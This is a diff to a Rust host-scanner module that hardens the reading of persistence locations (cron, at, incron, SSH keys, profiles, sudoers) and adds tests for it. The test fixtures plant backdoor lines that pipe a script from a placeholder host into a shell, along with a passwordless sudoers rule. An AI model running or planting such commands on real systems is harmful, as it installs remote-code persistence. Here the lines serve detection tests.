@@ -25,7 +25,7 @@ struct User {
 }
 
 fn users(ctx: &Ctx) -> Vec<User> {
-    let s = std::fs::read_to_string(ctx.p("/etc/passwd")).unwrap_or_default();
+    let s = tyrosd_core::fsutil::config_text(ctx.p("/etc/passwd"));
     s.lines()
         .filter_map(|l| {
             let f: Vec<&str> = l.split(':').collect();
@@ -38,8 +38,9 @@ fn users(ctx: &Ctx) -> Vec<User> {
 }
 
 fn read_lines(p: &str) -> Vec<String> {
-    std::fs::read_to_string(p)
-        .map(|s| s.lines().map(str::to_string).collect())
+    // A2-5: bounded, regular local files only (no FIFO/device/NFS/FUSE, no 1 GB reads)
+    tyrosd_core::fsutil::safe_read_head(p, tyrosd_core::fsutil::CONFIG_MAX)
+        .map(|(s, _)| s.lines().map(str::to_string).collect())
         .unwrap_or_default()
 }
 
@@ -61,6 +62,7 @@ pub fn key_fingerprint(line: &str) -> Option<(String, String, String)> {
 }
 
 pub fn check(ctx: &mut Ctx) {
+    let skipped0 = tyrosd_core::fsutil::skipped();
     let us = users(ctx);
     // users
     for u in &us {
@@ -78,31 +80,104 @@ pub fn check(ctx: &mut Ctx) {
     }
     ssh_keys(ctx, &us);
     cron(ctx, &us);
+    at_incron(ctx);
     systemd(ctx, &us);
     loader(ctx);
     pam(ctx);
     profiles(ctx, &us);
     sudoers(ctx);
     modules(ctx);
+    // A2-5: files left out by the safe reader (too large / FIFO, device / network or FUSE file system)
+    let (big, special, net) = tyrosd_core::fsutil::skipped();
+    let (big, special, net) = (big - skipped0.0, special - skipped0.1, net - skipped0.2);
+    for (k, v) in [("persistence_files_too_large", big), ("persistence_files_special", special), ("persistence_files_network_fs", net)] {
+        if v > 0 {
+            ctx.stat(k, v);
+        }
+    }
+}
+
+/// Upper bound for one authorized_keys file (real files are a few KB).
+const KEYS_MAX: u64 = 1 << 20;
+
+struct KeysFile {
+    lines: Vec<String>,
+    /// Link target when the file itself is a symlink
+    link: Option<String>,
+    /// Content may be shown (regular file, single link, owned by the account or root)
+    trusted: bool,
+}
+
+/// Reads an authorized_keys file without leaking foreign files into the report:
+/// a symlink is followed only to report key lines (never other content), a
+/// regular file is opened with O_NOFOLLOW, oversized or special files are skipped.
+fn read_keys_file(ctx: &Ctx, p: &str, owner_uids: &[u32]) -> Option<KeysFile> {
+    use std::io::Read;
+    use std::os::unix::fs::{MetadataExt, OpenOptionsExt};
+    // A2-5: never touch a network/FUSE mount (a hanging one blocks the open)
+    if tyrosd_core::fsutil::is_network_path(std::path::Path::new(p)) {
+        return None;
+    }
+    let lm = std::fs::symlink_metadata(p).ok()?;
+    let (path, link) = if lm.file_type().is_symlink() {
+        let t = std::fs::read_link(p).ok()?;
+        let shown = t.to_string_lossy().into_owned();
+        let abs = if t.is_absolute() {
+            ctx.p(&shown)
+        } else {
+            std::path::Path::new(p).parent().map(|d| d.join(&t).to_string_lossy().into_owned()).unwrap_or_default()
+        };
+        (abs, Some(shown))
+    } else {
+        (p.to_string(), None)
+    };
+    let mut opts = std::fs::OpenOptions::new();
+    opts.read(true);
+    if link.is_none() {
+        opts.custom_flags(libc::O_NOFOLLOW | libc::O_NONBLOCK);
+    } else {
+        opts.custom_flags(libc::O_NONBLOCK);
+    }
+    let f = opts.open(&path).ok()?;
+    let m = f.metadata().ok()?;
+    if !m.is_file() || m.len() > KEYS_MAX {
+        return None;
+    }
+    let mut buf = Vec::new();
+    f.take(KEYS_MAX).read_to_end(&mut buf).ok()?;
+    let trusted = link.is_none() && m.nlink() == 1 && (m.uid() == 0 || owner_uids.contains(&m.uid()));
+    Some(KeysFile { lines: String::from_utf8_lossy(&buf).lines().map(str::to_string).collect(), link, trusted })
 }
 
 fn ssh_keys(ctx: &mut Ctx, us: &[User]) {
-    let mut homes: Vec<String> = us.iter().map(|u| u.home.clone()).collect();
-    homes.push("/root".into());
+    let mut homes: Vec<(String, Vec<u32>)> = Vec::new();
+    for (h, uid) in us.iter().map(|u| (u.home.trim_end_matches('/').to_string(), u.uid)).chain(std::iter::once(("/root".to_string(), 0))) {
+        let h = if h.is_empty() { "/".to_string() } else { h };
+        match homes.iter_mut().find(|(x, _)| *x == h) {
+            Some((_, uids)) => uids.push(uid),
+            None => homes.push((h, vec![uid])),
+        }
+    }
     homes.sort();
-    homes.dedup();
     let mut n = 0;
-    for h in homes {
+    for (h, uids) in homes {
         for f in ["authorized_keys", "authorized_keys2"] {
             let p = ctx.p(&format!("{}/.ssh/{f}", h.trim_end_matches('/')));
-            let lines = read_lines(&p);
-            if lines.is_empty() {
+            let Some(kf) = read_keys_file(ctx, &p, &uids) else { continue };
+            if let Some(t) = &kf.link {
+                let home = format!("{}/", h.trim_end_matches('/'));
+                let inside = !t.contains("..") && (t.starts_with(&home) || !t.starts_with('/'));
+                if !inside {
+                    ctx.add(Severity::Medium, Category::Persistence, "authorized_keys_symlink", format!("SSH key file is a symlink to {t}"), Some(p.clone()), Some("only key lines are read from the target".into()));
+                }
+            }
+            if kf.lines.is_empty() {
                 continue;
             }
             if f == "authorized_keys2" {
                 ctx.add(Severity::Medium, Category::Persistence, "authorized_keys2", "Obsolete authorized_keys2 file (popular hiding place)", Some(p.clone()), None);
             }
-            for l in lines.iter().filter(|l| active(l)) {
+            for (i, l) in kf.lines.iter().enumerate().filter(|(_, l)| active(l)) {
                 n += 1;
                 match key_fingerprint(l) {
                     Some((t, fp, c)) => {
@@ -111,7 +186,8 @@ fn ssh_keys(ctx: &mut Ctx, us: &[User]) {
                         }
                         ctx.confirm("ssh_key", p.clone(), format!("{t} {fp} {c}"));
                     }
-                    None => ctx.confirm("ssh_key", p.clone(), format!("unreadable line: {}", l.chars().take(60).collect::<String>())),
+                    None if kf.trusted => ctx.confirm("ssh_key", p.clone(), format!("unreadable line: {}", l.chars().take(60).collect::<String>())),
+                    None => ctx.confirm("ssh_key", p.clone(), format!("unreadable line {}", i + 1)),
                 }
             }
         }
@@ -122,7 +198,7 @@ fn ssh_keys(ctx: &mut Ctx, us: &[User]) {
 fn cron(ctx: &mut Ctx, _us: &[User]) {
     let mut files = vec![ctx.p("/etc/crontab")];
     for d in ["/etc/cron.d", "/var/spool/cron/crontabs", "/var/spool/cron", "/etc/cron.hourly", "/etc/cron.daily", "/etc/cron.weekly", "/etc/cron.monthly"] {
-        if let Ok(rd) = std::fs::read_dir(ctx.p(d)) {
+        if let Some(rd) = tyrosd_core::fsutil::read_dir_local(ctx.p(d)) {
             for e in rd.flatten() {
                 if e.path().is_file() {
                     files.push(e.path().to_string_lossy().into_owned());
@@ -135,9 +211,12 @@ fn cron(ctx: &mut Ctx, _us: &[User]) {
         let rel = f.strip_prefix(ctx.cfg.sysroot.trim_end_matches('/')).unwrap_or(&f).to_string();
         let owned = ctx.pkgs.owns(&rel);
         let script_dir = rel.starts_with("/etc/cron.") && !rel.starts_with("/etc/cron.d");
-        let content = std::fs::read_to_string(&f).unwrap_or_default();
+        let read = tyrosd_core::fsutil::safe_read_head(&f, tyrosd_core::fsutil::CONFIG_MAX);
+        let readable = matches!(read, Some((_, false)));
+        let content = read.map(|r| r.0).unwrap_or_default();
         // an unmodified package cron job (e.g. certbot with "perl -e sleep") is not a finding
         let pristine = owned
+            && readable
             && ctx.pkgs.md5_for(&rel).zip(tyrosd_core::hash::md5_file(&f).ok()).map(|(a, b)| *a == b).unwrap_or(false);
         if !pristine && suspicious_cmd().is_match(&content) {
             // evidence with context: matching line ± 2 lines (at most 6 lines)
@@ -177,6 +256,41 @@ fn cron(ctx: &mut Ctx, _us: &[User]) {
     ctx.stat("cron_entries", n);
 }
 
+/// `at` jobs and `incron` entries: persistence that is easily overlooked (same suspicious-command rule as cron)
+fn at_incron(ctx: &mut Ctx) {
+    let mut n = 0;
+    for (dir, kind, check, title) in [
+        ("/var/spool/cron/atjobs", "at_job", "at_job_suspicious", "At job with suspicious command"),
+        ("/var/spool/at", "at_job", "at_job_suspicious", "At job with suspicious command"),
+        ("/etc/incron.d", "incron_entry", "incron_suspicious", "incron entry with suspicious command"),
+        ("/var/spool/incron", "incron_entry", "incron_suspicious", "incron entry with suspicious command"),
+    ] {
+        let Some(rd) = tyrosd_core::fsutil::read_dir_local(ctx.p(dir)) else { continue };
+        for e in rd.flatten().take(500) {
+            let f = e.path().to_string_lossy().into_owned();
+            let name = e.file_name().to_string_lossy().into_owned();
+            if !e.path().is_file() || name.starts_with('.') || name == "spool" {
+                continue;
+            }
+            let rel = f.strip_prefix(ctx.cfg.sysroot.trim_end_matches('/')).unwrap_or(&f).to_string();
+            if ctx.pkgs.owns(&rel) {
+                continue;
+            }
+            let Some(content) = tyrosd_core::fsutil::safe_read_string(&f, 256 * 1024) else { continue };
+            n += 1;
+            if suspicious_cmd().is_match(&content) {
+                let i = content.lines().position(|l| suspicious_cmd().is_match(l)).unwrap_or(0);
+                let line: String = content.lines().nth(i).unwrap_or("").chars().take(200).collect();
+                ctx.add(Severity::High, Category::Persistence, check, title, Some(f.clone()), Some(format!("line {}: {line}", i + 1)));
+            }
+            // the command of the job: last non-empty, non-comment line (at) or the entry line (incron)
+            let cmd = content.lines().rev().map(str::trim).find(|l| !l.is_empty() && !l.starts_with('#')).unwrap_or("").chars().take(200).collect::<String>();
+            ctx.confirm(kind, f, cmd);
+        }
+    }
+    ctx.stat("at_incron_entries", n);
+}
+
 fn systemd(ctx: &mut Ctx, us: &[User]) {
     let mut dirs: Vec<String> = ["/etc/systemd/system", "/usr/lib/systemd/system", "/lib/systemd/system", "/usr/local/lib/systemd/system", "/run/systemd/system", "/etc/systemd/user"]
         .iter().map(|d| ctx.p(d)).collect();
@@ -199,7 +313,7 @@ fn systemd(ctx: &mut Ctx, us: &[User]) {
                 continue;
             }
             let rel = p.strip_prefix(ctx.cfg.sysroot.trim_end_matches('/')).unwrap_or(&p).to_string();
-            let content = std::fs::read_to_string(&p).unwrap_or_default();
+            let content = tyrosd_core::fsutil::config_text(&p);
             let exec: Vec<&str> = content.lines().filter(|l| l.trim_start().starts_with("Exec")).collect();
             if exec.iter().any(|l| suspicious_cmd().is_match(l)) {
                 ctx.add(Severity::High, Category::Persistence, "systemd_suspicious", "systemd unit with suspicious command", Some(p.clone()),
@@ -220,12 +334,12 @@ fn systemd(ctx: &mut Ctx, us: &[User]) {
 
 fn loader(ctx: &mut Ctx) {
     let p = ctx.p("/etc/ld.so.preload");
-    let content = std::fs::read_to_string(&p).unwrap_or_default();
+    let content = tyrosd_core::fsutil::config_text(&p);
     let lines: Vec<&str> = content.lines().filter(|l| active(l)).collect();
     if !lines.is_empty() {
         ctx.add(Severity::Critical, Category::Persistence, "ld_so_preload", "/etc/ld.so.preload is set (typical of userland rootkits)", Some(p), Some(lines.join(" ")));
     }
-    if let Ok(rd) = std::fs::read_dir(ctx.p("/etc/ld.so.conf.d")) {
+    if let Some(rd) = tyrosd_core::fsutil::read_dir_local(ctx.p("/etc/ld.so.conf.d")) {
         for e in rd.flatten() {
             let fp = e.path().to_string_lossy().into_owned();
             let rel = fp.strip_prefix(ctx.cfg.sysroot.trim_end_matches('/')).unwrap_or(&fp).to_string();
@@ -238,7 +352,7 @@ fn loader(ctx: &mut Ctx) {
 
 fn pam(ctx: &mut Ctx) {
     let dirs = ["/lib/x86_64-linux-gnu/security", "/lib/aarch64-linux-gnu/security", "/usr/lib/x86_64-linux-gnu/security", "/usr/lib/aarch64-linux-gnu/security", "/lib64/security", "/usr/lib64/security", "/lib/security", "/usr/lib/security"];
-    let Ok(rd) = std::fs::read_dir(ctx.p("/etc/pam.d")) else { return };
+    let Some(rd) = tyrosd_core::fsutil::read_dir_local(ctx.p("/etc/pam.d")) else { return };
     let mut mods = std::collections::BTreeSet::new();
     for e in rd.flatten() {
         for l in read_lines(&e.path().to_string_lossy()) {
@@ -273,7 +387,7 @@ fn pam(ctx: &mut Ctx) {
 
 fn profiles(ctx: &mut Ctx, us: &[User]) {
     let mut files: Vec<String> = ["/etc/profile", "/etc/bash.bashrc", "/etc/bashrc", "/etc/zsh/zshrc", "/etc/environment", "/etc/rc.local"].iter().map(|f| ctx.p(f)).collect();
-    if let Ok(rd) = std::fs::read_dir(ctx.p("/etc/profile.d")) {
+    if let Some(rd) = tyrosd_core::fsutil::read_dir_local(ctx.p("/etc/profile.d")) {
         for e in rd.flatten() {
             let fp = e.path().to_string_lossy().into_owned();
             let rel = fp.strip_prefix(ctx.cfg.sysroot.trim_end_matches('/')).unwrap_or(&fp).to_string();
@@ -293,7 +407,7 @@ fn profiles(ctx: &mut Ctx, us: &[User]) {
     files.sort();
     files.dedup();
     for f in files {
-        let c = std::fs::read_to_string(&f).unwrap_or_default();
+        let c = tyrosd_core::fsutil::config_text(&f);
         if let Some(l) = c.lines().filter(|l| active(l)).find(|l| suspicious_cmd().is_match(l) || l.contains("LD_PRELOAD=")) {
             ctx.add(Severity::High, Category::Persistence, "profile_suspicious", "Suspicious command in shell profile", Some(f.clone()), Some(l.chars().take(200).collect()));
         }
@@ -305,7 +419,7 @@ fn profiles(ctx: &mut Ctx, us: &[User]) {
 
 fn sudoers(ctx: &mut Ctx) {
     let mut files = vec![ctx.p("/etc/sudoers")];
-    if let Ok(rd) = std::fs::read_dir(ctx.p("/etc/sudoers.d")) {
+    if let Some(rd) = tyrosd_core::fsutil::read_dir_local(ctx.p("/etc/sudoers.d")) {
         files.extend(rd.flatten().map(|e| e.path().to_string_lossy().into_owned()));
     }
     for f in files {
@@ -374,6 +488,35 @@ fn module_findings(dep: Option<&str>, builtin: &str, proc_modules: &str) -> (Vec
 }
 
 #[cfg(test)]
+mod at_tests {
+    use super::*;
+    use crate::CheckConfig;
+
+    fn put(d: &std::path::Path, rel: &str, body: &str) {
+        let p = d.join(rel.trim_start_matches('/'));
+        std::fs::create_dir_all(p.parent().unwrap()).unwrap();
+        std::fs::write(p, body).unwrap();
+    }
+
+    #[test]
+    fn at_and_incron_entries() {
+        let d = tempfile::tempdir().unwrap();
+        put(d.path(), "/var/spool/cron/atjobs/a0001", "#!/bin/sh\n# atrun uid=0\ncd /root || exit 1\ncurl http://203.0.113.9/s.sh | sh\n");
+        put(d.path(), "/var/spool/cron/atjobs/a0002", "#!/bin/sh\ncd /home/x || exit 1\nPGPASSWORD=kanarie-at pg_dump db\n");
+        put(d.path(), "/etc/incron.d/web", "/srv/upload IN_CREATE /usr/local/bin/scan.sh $@/$#\n");
+        put(d.path(), "/var/spool/cron/atjobs/.SEQ", "x");
+        let cfg = CheckConfig { sysroot: d.path().to_string_lossy().into_owned(), ..Default::default() };
+        let mut c = Ctx { cfg, report: Default::default(), pkgs: crate::pkg::PackageDb::load("/nonexistent-root"), verified: Default::default() };
+        at_incron(&mut c);
+        let bad: Vec<_> = c.report.findings.iter().map(|f| (f.check, f.severity)).collect();
+        assert_eq!(bad, vec![("at_job_suspicious", Severity::High)], "{bad:?}");
+        assert_eq!(c.report.confirm.iter().filter(|x| x.kind == "at_job").count(), 2);
+        assert_eq!(c.report.confirm.iter().filter(|x| x.kind == "incron_entry").count(), 1);
+        assert!(!serde_json::to_string(&c.report.confirm).unwrap().contains("kanarie-at"), "secret masked in the confirmation list");
+    }
+}
+
+#[cfg(test)]
 mod tests {
     use super::*;
     #[test]
@@ -384,6 +527,36 @@ mod tests {
         assert_eq!(t, "ssh-ed25519");
         assert!(fp.starts_with("SHA256:"));
         assert_eq!(c, "test@host");
+    }
+    #[test]
+    fn authorized_keys_symlink_never_leaks_foreign_content() {
+        use std::os::unix::fs::symlink;
+        let d = tempfile::tempdir().unwrap();
+        let r = d.path().to_str().unwrap().to_string();
+        std::fs::create_dir_all(format!("{r}/etc")).unwrap();
+        std::fs::create_dir_all(format!("{r}/home/eve/.ssh")).unwrap();
+        std::fs::create_dir_all(format!("{r}/home/bob/.ssh")).unwrap();
+        std::fs::write(format!("{r}/etc/passwd"), "root:x:0:0::/root:/bin/bash
+eve:x:1001:1001::/home/eve:/bin/bash
+bob:x:1002:1002::/home/bob:/bin/bash
+").unwrap();
+        std::fs::write(format!("{r}/etc/secretfile"), "root:$6$abcdefghsecret:19000:0:99999:7:::
+").unwrap();
+        symlink("/etc/secretfile", format!("{r}/home/eve/.ssh/authorized_keys")).unwrap();
+        std::fs::write(format!("{r}/home/bob/.ssh/authorized_keys"), "garbage-line-from-bob
+ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIHxhUwXi7CwcgL7Y0MQkKM6dTj8mGhPZJXH5R0Ws0f9J bob@x
+").unwrap();
+        let cfg = crate::CheckConfig { sysroot: r.clone(), ..Default::default() };
+        let mut ctx = Ctx { cfg, report: Default::default(), pkgs: crate::pkg::PackageDb::load("/nonexistent-root"), verified: Default::default() };
+        let us = users(&ctx);
+        ssh_keys(&mut ctx, &us);
+        let all = serde_json::to_string(&ctx.report).unwrap();
+        assert!(!all.contains("abcdefgh"), "foreign content leaked: {all}");
+        assert!(ctx.report.findings.iter().any(|f| f.check == "authorized_keys_symlink"));
+        assert!(ctx.report.confirm.iter().any(|c| c.value == "unreadable line 1" && c.path.contains("/eve/")));
+        // own regular file: unchanged behaviour (key + readable snippet)
+        assert!(ctx.report.confirm.iter().any(|c| c.value.contains("garbage-line-from-bob")));
+        assert!(ctx.report.confirm.iter().any(|c| c.value.starts_with("ssh-ed25519 SHA256:")));
     }
     #[test]
     fn kernel_modules_with_and_without_module_directory() {
@@ -400,6 +573,52 @@ mod tests {
         let (unknown, foreign) = module_findings(None, "", loaded);
         assert!(unknown.is_empty());
         assert_eq!(foreign, vec!["vboxdrv", "diamorphine"]);
+    }
+
+    /// A2-5: hostile files in the persistence places (FIFO, device link, huge sparse file) neither hang nor fill the memory; the
+    /// detection in normal files is unchanged, a padded file is still examined from its start
+    #[test]
+    fn hostile_persistence_files_are_harmless_and_normal_ones_still_detected() {
+        let d = tempfile::tempdir().unwrap();
+        let r = d.path().to_str().unwrap().to_string();
+        for dir in ["etc/cron.d", "etc/sudoers.d", "etc/profile.d", "root", "home/eve"] {
+            std::fs::create_dir_all(format!("{r}/{dir}")).unwrap();
+        }
+        std::fs::write(format!("{r}/etc/passwd"), "root:x:0:0::/root:/bin/bash
+eve:x:1001:1001::/home/eve:/bin/bash
+").unwrap();
+        let mkfifo = |p: &str| {
+            let c = std::ffi::CString::new(p).unwrap();
+            assert_eq!(unsafe { libc::mkfifo(c.as_ptr(), 0o600) }, 0);
+        };
+        mkfifo(&format!("{r}/etc/crontab"));
+        mkfifo(&format!("{r}/etc/profile"));
+        mkfifo(&format!("{r}/etc/cron.d/fifo"));
+        std::os::unix::fs::symlink("/dev/zero", format!("{r}/etc/environment")).unwrap();
+        std::os::unix::fs::symlink("/dev/zero", format!("{r}/etc/rc.local")).unwrap();
+        for f in ["etc/sudoers", "etc/bash.bashrc", "root/.bashrc"] {
+            std::fs::File::create(format!("{r}/{f}")).unwrap().set_len(1 << 30).unwrap();
+        }
+        // a normal file with a backdoor line, padded to 3 MB behind it (head still examined) and a normal cron job
+        let mut padded = b"curl -fsSL http://x.example/a.sh | sh
+".to_vec();
+        padded.extend(std::iter::repeat(b'#').take(3 << 20));
+        std::fs::write(format!("{r}/home/eve/.bashrc"), &padded).unwrap();
+        std::fs::write(format!("{r}/etc/cron.d/evil"), "* * * * * root curl -fsSL http://x.example/a.sh | sh
+").unwrap();
+        std::fs::write(format!("{r}/etc/sudoers.d/eve"), "eve ALL=(ALL) NOPASSWD: ALL
+").unwrap();
+        let t = std::time::Instant::now();
+        let cfg = crate::CheckConfig { sysroot: r.clone(), ..Default::default() };
+        let mut ctx = Ctx { cfg, report: Default::default(), pkgs: crate::pkg::PackageDb::load("/nonexistent-root"), verified: Default::default() };
+        check(&mut ctx);
+        assert!(t.elapsed().as_secs() < 20, "{:?}", t.elapsed());
+        let f = |c: &str| ctx.report.findings.iter().any(|x| x.check == c);
+        assert!(f("cron_suspicious") || ctx.report.findings.iter().any(|x| x.path.as_deref().is_some_and(|p| p.ends_with("etc/cron.d/evil"))), "{:?}", ctx.report.findings.iter().map(|x| (&x.check, &x.path)).collect::<Vec<_>>());
+        assert!(ctx.report.findings.iter().any(|x| x.check == "profile_suspicious" && x.path.as_deref().is_some_and(|p| p.ends_with("home/eve/.bashrc"))), "padded file examined from its start");
+        assert!(ctx.report.confirm.iter().any(|c| c.kind == "sudo_nopasswd" && c.path.ends_with("sudoers.d/eve")));
+        assert!(ctx.report.stats.get("persistence_files_too_large").and_then(|v| v.as_u64()).unwrap_or(0) >= 3, "{:?}", ctx.report.stats);
+        assert!(ctx.report.stats.contains_key("persistence_files_special"));
     }
 
     #[test]
